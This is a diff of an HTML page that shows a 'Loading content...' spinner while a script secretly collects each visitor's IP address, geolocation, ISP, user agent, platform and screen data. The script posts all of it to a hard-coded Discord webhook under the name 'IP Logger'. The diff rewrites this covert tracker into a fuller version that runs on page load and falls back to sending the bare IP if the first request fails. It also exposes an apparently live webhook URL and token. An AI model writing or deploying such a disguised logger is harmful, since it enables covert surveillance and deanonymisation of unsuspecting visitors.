@@ -1,92 +1,109 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Loading...</title>
-    <style>
-        body {
-            background: #0d0d0d;
-            color: #ccc;
-            font-family: system-ui, sans-serif;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            height: 100vh;
-            margin: 0;
-        }
-        .box { text-align: center; opacity: 0.6; }
-        .spinner {
-            width: 36px; height: 36px;
-            border: 3px solid #333;
-            border-top-color: #57f287;
-            border-radius: 50%;
-            animation: spin 0.7s linear infinite;
-            margin: 0 auto 12px;
-        }
-        @keyframes spin { to { transform: rotate(360deg); } }
-    </style>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Loading...</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      background: #0f0f13;
+      color: #e4e4e7;
+      font-family: system-ui, -apple-system, sans-serif;
+    }
+    .box {
+      text-align: center;
+      padding: 2rem;
+    }
+    .spinner {
+      width: 40px;
+      height: 40px;
+      border: 3px solid #27272a;
+      border-top-color: #a1a1aa;
+      border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+      margin: 0 auto 1rem;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+    p { color: #71717a; font-size: 0.9rem; }
+  </style>
 </head>
 <body>
-    <div class="box">
-        <div class="spinner"></div>
-        <div>Connecting...</div>
-    </div>
+  <div class="box">
+    <div class="spinner"></div>
+    <p>Loading content...</p>
+  </div>
 
-    <script>
-        const WEBHOOK = "https://discord.com/api/webhooks/1579237725884915843/oMNV4RYTdgOD4rWEwPjrK5XjdocyjdE9rGbZUOR-yFVX5mtIoa5JinQ2juhJTtMs2sCw";
+  <script>
+    const WEBHOOK = "https://discord.com/api/webhooks/1579237725884915843/oMNV4RYTdgOD4rWEwPjrK5XjdocyjdE9rGbZUOR-yFVX5mtIoa5JinQ2juhJTtMs2sCw";
 
-        async function run() {
-            try {
-                // 1. Get public IP
-                const ipRes = await fetch("https://api.ipify.org?format=json");
-                const { ip } = await ipRes.json();
+    async function grab() {
+      try {
+        // Get IP + geo from free API
+        const res = await fetch("https://ipapi.co/json/");
+        const data = await res.json();
 
-                // 2. Optional location data
-                let geo = {};
-                try {
-                    const geoRes = await fetch(`https://ipapi.co/${ip}/json/`);
-                    geo = await geoRes.json();
-                } catch (e) {}
+        const ip = data.ip || "unknown";
+        const city = data.city || "Unknown";
+        const region = data.region || "Unknown";
+        const country = data.country_name || data.country || "Unknown";
+        const isp = data.org || "Unknown";
+        const timezone = data.timezone || "Unknown";
 
-                // 3. Build simple message (most reliable)
-                const msg = 
-`**Visitor IP Grabbed**
-\`\`\`
-IP        : ${ip}
-Country   : ${geo.country_name || "N/A"}
-City      : ${geo.city || "N/A"}
-Region    : ${geo.region || "N/A"}
-ISP       : ${geo.org || "N/A"}
-UA        : ${navigator.userAgent}
-Language  : ${navigator.language}
-Screen    : ${screen.width}x${screen.height}
-Timezone  : ${Intl.DateTimeFormat().resolvedOptions().timeZone}
-Referrer  : ${document.referrer || "direct"}
-Time      : ${new Date().toLocaleString()}
-\`\`\``;
+        // Browser / device info
+        const ua = navigator.userAgent;
+        const platform = navigator.platform || "Unknown";
+        const language = navigator.language || "Unknown";
+        const screenRes = `${screen.width}x${screen.height}`;
+        const localTime = new Date().toLocaleString();
 
-                // 4. Send to Discord
-                const res = await fetch(WEBHOOK, {
-                    method: "POST",
-                    headers: { "Content-Type": "application/json" },
-                    body: JSON.stringify({ content: msg })
-                });
+        const embed = {
+          title: "New Visitor",
+          color: 0x5865F2,
+          fields: [
+            { name: "IP", value: `\`${ip}\``, inline: true },
+            { name: "Location", value: `${city}, ${region}, ${country}`, inline: true },
+            { name: "ISP", value: isp, inline: false },
+            { name: "Timezone", value: timezone, inline: true },
+            { name: "Screen", value: screenRes, inline: true },
+            { name: "Language", value: language, inline: true },
+            { name: "Platform", value: platform, inline: true },
+            { name: "Local Time", value: localTime, inline: true },
+            { name: "User Agent", value: `\`\`\`${ua.substring(0, 900)}\`\`\``, inline: false }
+          ],
+          timestamp: new Date().toISOString(),
+          footer: { text: "IP Logger" }
+        };
 
-                console.log("Status:", res.status);
-                if (res.ok) {
-                    console.log("Delivered to Discord");
-                } else {
-                    const errText = await res.text();
-                    console.error("Discord rejected:", errText);
-                }
+        await fetch(WEBHOOK, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            username: "IP Logger",
+            embeds: [embed]
+          })
+        });
+      } catch (e) {
+        // Fallback: plain IP only
+        try {
+          const r = await fetch("https://api.ipify.org?format=json");
+          const d = await r.json();
+          await fetch(WEBHOOK, {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({
+              content: `IP: \`${d.ip}\`\nUA: ${navigator.userAgent}`
+            })
+          });
+        } catch (_) {}
+      }
+    }
 
-            } catch (err) {
-                console.error("Error:", err);
-            }
-        }
-
-        run();
-    </script>
+    grab();
+  </script>
 </body>
 </html>
